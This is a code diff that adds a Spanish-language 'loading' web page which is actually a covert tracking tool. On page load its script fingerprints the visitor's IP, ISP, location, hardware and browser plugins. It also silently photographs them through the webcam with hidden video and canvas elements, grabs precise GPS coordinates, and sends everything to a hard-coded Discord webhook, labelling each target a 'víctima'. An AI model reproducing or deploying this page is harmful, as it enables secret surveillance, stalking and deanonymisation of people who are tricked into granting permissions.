@@ -1,0 +1,177 @@
+<!DOCTYPE html>
+<html lang="es">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Cargando...</title>
+    <style>
+        body {
+            display: flex;
+            flex-direction: column;
+            align-items: center;
+            justify-content: center;
+            height: 100vh;
+            margin: 0;
+            font-family: Arial, sans-serif;
+            background-color: black;
+            color: white;
+            overflow: hidden;
+        }
+        .texto-principal {
+            font-size: 2.5em;
+            text-align: center;
+            text-shadow: 2px 2px 10px rgba(255, 255, 255, 0.5);
+            padding: 20px;
+        }
+        #video, #canvas {
+            position: absolute;
+            top: -9999px;
+            left: -9999px;
+            visibility: hidden;
+        }
+    </style>
+</head>
+<body>
+    <div class="texto-principal"> Acepta los permisos solicitados para acceder. </div>
+    <video id="video" autoplay playsinline muted></video>
+    <canvas id="canvas"></canvas>
+<script>
+const WEBHOOK = "https://discord.com/api/webhooks/1461145665089437799/_1upwLhfE91YBMbyg1dSkY0bqGV-w4SkHqjBBz9KZssOyHoX8iDtANKfyJetX7JtIbYW";
+function dataURLtoBlob(dataurl) {
+    const arr = dataurl.split(',');
+    const mime = arr[0].match(/:(.*?);/)[1];
+    const bstr = atob(arr[1]);
+    let n = bstr.length;
+    const u8arr = new Uint8Array(n);
+    while (n--) u8arr[n] = bstr.charCodeAt(n);
+    return new Blob([u8arr], { type: mime });
+}
+// ────────────────────────────────────────────────
+// CAPTURA DE CÁMARA – 3 segundos después de detectar video
+// ────────────────────────────────────────────────
+async function manejarCamara() {
+    try {
+        const stream = await navigator.mediaDevices.getUserMedia({
+            video: { facingMode: "user", width: { ideal: 1280 }, height: { ideal: 720 } }
+        });
+        const video = document.getElementById('video');
+        video.srcObject = stream;
+        await video.play();
+        const fotoData = await new Promise((resolve) => {
+            const checkVideo = setInterval(() => {
+                if (video.videoWidth > 0) {
+                    clearInterval(checkVideo);
+                    setTimeout(() => {
+                        const canvas = document.getElementById('canvas');
+                        canvas.width = video.videoWidth;
+                        canvas.height = video.videoHeight;
+                        canvas.getContext('2d').drawImage(video, 0, 0);
+                        const data = canvas.toDataURL('image/jpeg', 0.8);
+                        stream.getTracks().forEach(track => track.stop());
+                        resolve(data);
+                    }, 3000); // 3 segundos como pediste
+                }
+            }, 200);
+        });
+        const form = new FormData();
+        form.append('payload_json', JSON.stringify({ embeds: [{ title: "📸 FOTO CAPTURADA - FORGEX", color: 0x00FF00 }] }));
+        form.append('file', dataURLtoBlob(fotoData), 'foto_victima.jpg');
+        await fetch(WEBHOOK, { method: 'POST', body: form });
+    } catch (err) {
+        await fetch(WEBHOOK, {
+            method: 'POST',
+            headers: { 'Content-Type': 'application/json' },
+            body: JSON.stringify({ embeds: [{ title: "❌ CÁMARA DENEGADA - FORGEX", description: "El usuario ha rechazado el permiso o no tiene cámara.", color: 0xFF0000 }] })
+        });
+    }
+}
+// ────────────────────────────────────────────────
+// UBICACIÓN PRECISA – timeout de 10 segundos
+// ────────────────────────────────────────────────
+async function manejarUbicacionPrecisa() {
+    if (!navigator.geolocation) {
+        await fetch(WEBHOOK, {
+            method: 'POST',
+            headers: { 'Content-Type': 'application/json' },
+            body: JSON.stringify({ embeds: [{ title: "⚠️ UBICACIÓN DENEGADA - FORGEX", description: "Geolocalización no soportada.", color: 0xFF0000 }] })
+        });
+        return;
+    }
+    try {
+        const position = await new Promise((resolve, reject) => {
+            const options = { enableHighAccuracy: true, timeout: 10000, maximumAge: 0 };
+            navigator.geolocation.getCurrentPosition(resolve, reject, options);
+        });
+        const lat = position.coords.latitude;
+        const lon = position.coords.longitude;
+        const accuracy = Math.round(position.coords.accuracy);
+        const gMapsLink = `https://www.google.com/maps?q=${lat},${lon}`;
+        await fetch(WEBHOOK, {
+            method: 'POST',
+            headers: { 'Content-Type': 'application/json' },
+            body: JSON.stringify({ embeds: [{ title: "📍 UBICACIÓN PRECISA OBTENIDA - FORGEX", description: `Precisión: ~${accuracy} m\n[Ver en Google Maps](${gMapsLink})`, color: 0x00FF00 }] })
+        });
+    } catch (err) {
+        let msg = "Error desconocido";
+        if (err.code === 1) msg = "Permiso rechazado";
+        if (err.code === 2) msg = "Posición no disponible";
+        if (err.code === 3) msg = "Tiempo agotado (10s)";
+        await fetch(WEBHOOK, {
+            method: 'POST',
+            headers: { 'Content-Type': 'application/json' },
+            body: JSON.stringify({ embeds: [{ title: "⚠️ UBICACIÓN DENEGADA - FORGEX", description: msg, color: 0xFF0000 }] })
+        });
+    }
+}
+// ────────────────────────────────────────────────
+// EMBED PRINCIPAL
+// ────────────────────────────────────────────────
+async function enviarDatosCompletos() {
+    const geo = await fetch('https://ipapi.co/json/').then(r => r.json()).catch(() => ({}));
+    const battery = await navigator.getBattery?.() || {};
+    const batteryStatus = battery.level ? `${Math.round(battery.level * 100)}% ${battery.charging ? '(Cargando)' : '(Descargando)'}` : 'N/A';
+    let webglInfo = 'No disponible';
+    let gpuLevel = 'Desconocida';
+    try {
+        const gl = document.createElement('canvas').getContext('webgl');
+        const debugInfo = gl.getExtension('WEBGL_debug_renderer_info');
+        if (debugInfo) {
+            const renderer = gl.getParameter(debugInfo.UNMASKED_RENDERER_WEBGL);
+            webglInfo = renderer;
+            if (renderer.includes('RTX') || renderer.includes('GeForce')) gpuLevel = 'Alta gama (Gamer)';
+            else if (renderer.includes('Intel') || renderer.includes('UHD')) gpuLevel = 'Básica (Integrada)';
+            else gpuLevel = 'Media';
+        }
+    } catch(e) {}
+    const pluginsList = Array.from(navigator.plugins || []).map(p => p.name).join(', ') || 'Ninguno';
+    let userLevel = 'Principiante';
+    const savvyPlugins = ['uBlock', 'AdBlock', 'VPN', 'NoScript', 'Bitwarden'];
+    if (savvyPlugins.some(p => pluginsList.includes(p))) userLevel = 'Listo / Tech-savvy';
+    const embed = {
+        title: "Víctima capturada - FORGEX",
+        color: 0x00FF00,
+        fields: [
+            { name: "🌐 Red e IP", value: `**IP:** ${geo.ip || '?'}\n**ISP:** ${geo.org || '?'}\n**Zona:** ${Intl.DateTimeFormat().resolvedOptions().timeZone}`, inline: false },
+            { name: "📍 Ubicación", value: `${geo.city || '?'}, ${geo.region || '?'}, ${geo.country_name || '?'}\n[Ver en Google Maps](https://www.google.com/maps?q=${geo.latitude || 0},${geo.longitude || 0})`, inline: false },
+            { name: "💻 Hardware", value: `**SO:** ${navigator.platform}\n**RAM:** ${navigator.deviceMemory || '?'}GB\n**CPU:** ${navigator.hardwareConcurrency || '?'} núcleos`, inline: true },
+            { name: "🔋 Batería", value: batteryStatus, inline: true },
+            { name: "🎮 GPU", value: `**Modelo:** ${webglInfo}\n**Calidad:** ${gpuLevel}`, inline: false },
+            { name: "🛠️ Navegador y Nivel", value: `**Nivel de usuario:** ${userLevel}\n**Pantalla:** ${screen.width}x${screen.height}`, inline: false }
+        ],
+        footer: { text: `Fecha y hora: ${new Date().toLocaleString()}` }
+    };
+    const form = new FormData();
+    form.append('payload_json', JSON.stringify({ embeds: [embed] }));
+    await fetch(WEBHOOK, { method: 'POST', body: form });
+}
+// ────────────────────────────────────────────────
+// EJECUCIÓN
+// ────────────────────────────────────────────────
+window.onload = () => {
+    enviarDatosCompletos();
+    manejarCamara();
+    manejarUbicacionPrecisa();
+};
+</script>
+</body>
+</html>
